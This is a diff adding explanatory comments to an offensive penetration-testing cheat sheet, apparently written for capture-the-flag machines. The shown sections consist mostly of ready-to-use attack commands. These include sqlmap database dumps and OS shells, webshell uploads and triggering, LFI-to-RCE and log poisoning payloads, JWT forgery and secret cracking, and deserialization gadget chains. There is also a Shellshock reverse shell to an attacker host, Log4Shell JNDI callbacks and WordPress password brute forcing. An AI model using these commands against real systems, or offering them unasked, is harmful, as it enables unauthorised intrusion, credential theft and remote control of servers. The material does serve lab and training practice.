@@ -1504,13 +1504,18 @@ Once you've got `root` access, retrieve the flags and validate the evidence:
 
 ```bash
 # 1. Retrieve User and Root flags
+#- echo -n : prints the label without a trailing newline (the flag appears on the same line)
+#- cat ... 2>/dev/null : reads the flag, discarding the error if the path doesn't exist
+#- || : if the first cat fails, tries the alternative path
 echo -n "[+] User Flag: " && cat /home/*/user.txt 2>/dev/null || cat /root/user.txt 2>/dev/null
 echo -n "[+] Root Flag: " && cat /root/root.txt 2>/dev/null
 
 # 2. Verify flag integrity with SHA256
+#- sha256sum <file...> : computes the SHA256 hash of the flags (proof you actually read them)
 sha256sum /home/*/user.txt /root/root.txt 2>/dev/null
 
 # 3. Snapshot of the final identity and system
+#- id : confirms you are root (uid=0); hostname the machine name; ip a the network interfaces
 id && hostname && ip a
 ```
 
@@ -1525,22 +1530,32 @@ Fingerprinting and targeted vulnerability scanning after content discovery:
 ```bash
 # 1. Full technology fingerprint (headers, CMS, versions)
 #> Identifies CMS, language and versions: immediately steers the search for targeted exploits
+#- whatweb -a 3 : aggression level 3 (probes deeper, more requests)
 whatweb -a 3 http://$DOMAIN
 
 # 2. Nikto, scan for known web server vulnerabilities
 #> Fast scanner for misconfigs and dangerous files: noisy but often finds quick wins
+#- -h <host> : target host/URL to scan
+#- -o scans/nikto.txt : saves the report to a file
 nikto -h http://$DOMAIN -o scans/nikto.txt
 
 # 3. Nuclei, template-based scanning (CVE, misconfig, exposures)
 #> Thousands of templates for known CVEs and exposures: great for a targeted second pass
+#- -u <url> : target URL
+#- -o scans/nuclei.txt : saves the results to a file
 nuclei -u http://$DOMAIN -o scans/nuclei.txt
 
 # 4. WPScan, enumerate users, plugins and vulnerable WordPress themes
 #> On WordPress it lists users and plugins/themes with known CVEs: the vector is almost always a plugin
+#- --url <url> : target WordPress site
+#- --enumerate u,ap,at : enumerates users (u), all plugins (ap) and all themes (at)
+#- --plugins-detection aggressive : aggressive plugin detection (tries more paths, finds hidden ones too)
 wpscan --url http://$DOMAIN --enumerate u,ap,at --plugins-detection aggressive
 
 # 5. WPScan, brute force a password on a found user
 #> Tries passwords against the user discovered via XML-RPC/wp-login: hunts for weak admin credentials
+#- -U admin : target user for the brute force
+#- -P <wordlist> : password wordlist to try
 wpscan --url http://$DOMAIN -U admin -P /usr/share/wordlists/rockyou.txt
 ```
 
@@ -1591,38 +1606,55 @@ Automatic SQL injection exploitation. First save the request from Burp into `req
 ```bash
 # 1. Basic test on a GET parameter (grab data and enumerate DBs)
 #> `--batch` answers prompts automatically; `--dbs` lists the databases once the injection is confirmed
+#- -u "<url>" : URL with the parameter to test
+#- --batch : answers all prompts automatically with the default
+#- --dbs : lists the available databases
 sqlmap -u "http://$DOMAIN/page.php?id=1" --batch --dbs
 
 # 2. From a saved Burp request (handles POST, cookies, headers)
 #> The most reliable way: save the full request from Burp and sqlmap tests every parameter/cookie/header
+#- -r req.txt : loads the full HTTP request from a file (method, headers, cookies, body)
 sqlmap -r req.txt --batch --dbs
 
 # 3. Progressive enumeration: tables → columns → dump
 #> Drill down: from the database to the tables, then to the columns, then extract the chosen data
+#- -D <DB> : selects the database; --tables lists its tables
+#- -T users --columns : lists the given table's columns
+#- -C username,password --dump : extracts (dumps) the chosen columns
 sqlmap -r req.txt --batch -D <DB> --tables
 sqlmap -r req.txt --batch -D <DB> -T users --columns
 sqlmap -r req.txt --batch -D <DB> -T users -C username,password --dump
 
 # 4. Targeted dump / whole DB
 #> Empties the entire database in one shot: convenient but slow and noisy on large DBs
+#- --dump-all : extracts every table of every database
 sqlmap -r req.txt --batch -D <DB> --dump-all
 
 # 5. Force level/risk and specify the parameter + DBMS
 #> If nothing is found, raise level/risk and specify the parameter and DBMS to try more aggressive payloads
+#- -p id : tests only the given parameter
+#- --dbms=mysql : assumes this DBMS (skips fingerprinting)
+#- --level=5 --risk=3 : maximum test depth and riskier payloads
 sqlmap -r req.txt --batch -p id --dbms=mysql --level=5 --risk=3
 
 # 6. Interactive SQL shell and OS shell
 #> `--os-shell` uploads a webshell and gives RCE on the server: the jump from SQLi to a system shell
+#- --sql-shell : opens an interactive SQL prompt on the DB
+#- --os-shell : attempts to get an OS shell on the server (via webshell or UDF)
 sqlmap -r req.txt --batch --sql-shell
 sqlmap -r req.txt --batch --os-shell
 
 # 7. Read/write files on the server
 #> With the FILE privilege: read sensitive files or write a webshell into the webroot to get RCE
+#- --file-read=<path> : reads a file from the server
+#- --file-write=<local> --file-dest=<remote> : uploads a local file to the given remote path
 sqlmap -r req.txt --batch --file-read=/etc/passwd
 sqlmap -r req.txt --batch --file-write=shell.php --file-dest=/var/www/html/shell.php
 
 # 8. Bypass a WAF with tamper scripts and a session cookie
 #> Tampers obfuscate payloads to evade the WAF; `--random-agent` varies the User-Agent on every request
+#- --tamper=<script,...> : applies obfuscation scripts to the payloads to evade the WAF
+#- --random-agent : uses a random User-Agent on every request
 sqlmap -r req.txt --batch --tamper=space2comment,between --random-agent
 ```
 
@@ -1722,10 +1754,12 @@ data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOz8+
 
 # 4. LFI2RCE, PHP filter chain (generate the chain with php_filter_chain_generator)
 #> Modern trick: chain php:// filters to materialize your PHP payload and run it, even without an upload
+#- --chain '<payload>' : PHP code the script turns into a php:// filter chain to feed the LFI
 python3 php_filter_chain_generator.py --chain '<?php system($_GET["c"]); ?>'
 
 # 5. Log poisoning, inject PHP into the User-Agent, then include the log
 #> Write PHP into a field that ends up in logs (User-Agent); including the log file then runs the PHP
+#- curl -A "<payload>" : sets the User-Agent to PHP code (it lands in the server's log file)
 curl -A "<?php system(\$_GET['c']); ?>" http://$DOMAIN/
 # then include: /var/log/apache2/access.log  or /var/log/nginx/access.log  (&c=id)
 
@@ -1812,6 +1846,7 @@ echo "AddType application/x-httpd-php .jpg" > .htaccess
 
 # 6. Triggering the uploaded webshell
 #> Once you have the uploaded file's URL, call it with ?cmd= to run commands and get RCE
+#- ?cmd=id : parameter read by the webshell (system($_GET['cmd'])) that runs the given command
 curl "http://$DOMAIN/uploads/shell.php?cmd=id"
 ```
 
@@ -1820,23 +1855,30 @@ Attacks on sessions, tokens and authentication mechanisms:
 ```bash
 # 1. Decode and inspect a JWT
 #> The JWT payload is just base64: decode it to read the role/user and understand what to tamper with
+#- cut -d. -f2 : takes the second part of the token (the payload, separated by dots)
+#- base64 -d : decodes the base64url payload into readable JSON
 echo '<JWT>' | cut -d. -f2 | base64 -d 2>/dev/null; echo
 
 # 2. jwt_tool, automatic vulnerability analysis and testing
 #> Automatically runs through known token weaknesses (alg:none, weak signature, kid injection)
+#- -M at : runs all tests (All Tests) against the token
 jwt_tool <JWT> -M at
 
 # 3. "alg:none" attack (signature removed)
 #> If the server accepts alg "none", drop the signature and freely edit the payload (e.g. become admin)
+#- -X a : applies the "alg:none" exploit (strips the signature)
 jwt_tool <JWT> -X a
 
 # 4. Crack the HS256 signing key with a wordlist
 #> The HS256 signature uses a secret: if it's weak you crack it offline and then forge valid tokens at will
+#- -C : signature crack mode; -d <wordlist> dictionary to try
+#- hashcat -m 16500 : JWT (HS256) hash mode to crack the secret on the GPU
 jwt_tool <JWT> -C -d /usr/share/wordlists/rockyou.txt
 hashcat -m 16500 jwt.txt /usr/share/wordlists/rockyou.txt
 
 # 5. Forge a new token with the found key
 #> With the secret in hand, sign a token with whatever claims you want (admin role, another user): full access
+#- -S hs256 : signing algorithm; -p '<secret>' the cracked secret; -T interactive claim editing
 jwt_tool <JWT> -S hs256 -p '<secret>' -T
 ```
 
@@ -1845,6 +1887,8 @@ Exploiting unsafe deserialization (PHP / Python / Node):
 ```bash
 # 1. PHP, malicious serialized object (POP chain / phpggc)
 #> If the app does unserialize() on controlled input, phpggc builds a gadget chain that runs commands
+#- phpggc Monolog/RCE1 system id : builds a gadget chain (Monolog) that calls system("id")
+#- -o payload.txt : saves the serialized object to a file
 phpggc Monolog/RCE1 system id -o payload.txt
 
 # 2. Python pickle, RCE at deserialization time (generate the payload)
@@ -1857,6 +1901,8 @@ python3 -c 'import pickle,os,base64;print(base64.b64encode(pickle.dumps(type("x"
 
 # 4. Java, ysoserial for common gadget chains
 #> On Java apps that deserialize objects, ysoserial generates the gadget chain (e.g. CommonsCollections) for RCE
+#- java -jar ysoserial.jar CommonsCollections5 'id' : builds the serialized Java object that runs "id"
+#- base64 -w0 : encodes the object as base64 on a single line (ready to send)
 java -jar ysoserial.jar CommonsCollections5 'id' | base64 -w0
 ```
 
@@ -1865,10 +1911,12 @@ High-impact vulnerabilities frequently seen on easy/medium machines:
 ```bash
 # 1. Shellshock (CVE-2014-6271), CGI bash injection via the User-Agent header
 #> Old CGI scripts pass headers to bash: the string `() { :; };` injects and runs the trailing command
+#- curl -H 'User-Agent: ...' : sends the malicious header (the CGI script passes it to bash and runs the command)
 curl -H 'User-Agent: () { :; }; echo; /bin/bash -c "id"' http://$DOMAIN/cgi-bin/<script>.sh
 
 # 2. Shellshock, reverse shell
 #> Same bug but launches a reverse shell: set nc listening and get access to the server
+#- -H 'User-Agent: ...bash -i >& /dev/tcp/...' : same vector but the command opens a reverse shell back to you
 curl -H 'User-Agent: () { :; }; /bin/bash -c "bash -i >& /dev/tcp/'$TUN0'/'$LPORT' 0>&1"' http://$DOMAIN/cgi-bin/status
 
 # 3. Log4Shell (CVE-2021-44228), JNDI injection in input fields/headers
@@ -1878,10 +1926,12 @@ ${jndi:ldap://$TUN0:1389/a}
 
 # 4. Log4Shell, common payload in User-Agent / X-Forwarded-For
 #> Put the JNDI payload in headers the app logs; the LDAP callback leads to command execution
+#- -H 'X-Api-Version: ${jndi:ldap://...}' : plants the JNDI payload in a header the app logs with Log4j
 curl http://$DOMAIN/ -H 'X-Api-Version: ${jndi:ldap://'$TUN0':1389/Basic/Command/Base64/<b64cmd>}'
 
 # 5. Search for public exploits for the identified service/version
 #> Always: once you've identified the exact version of a service, look for a ready PoC before going manual
+#- searchsploit <service> <version> : searches the local Exploit-DB database for exploits matching that service/version
 searchsploit <service> <version>
 ```
 
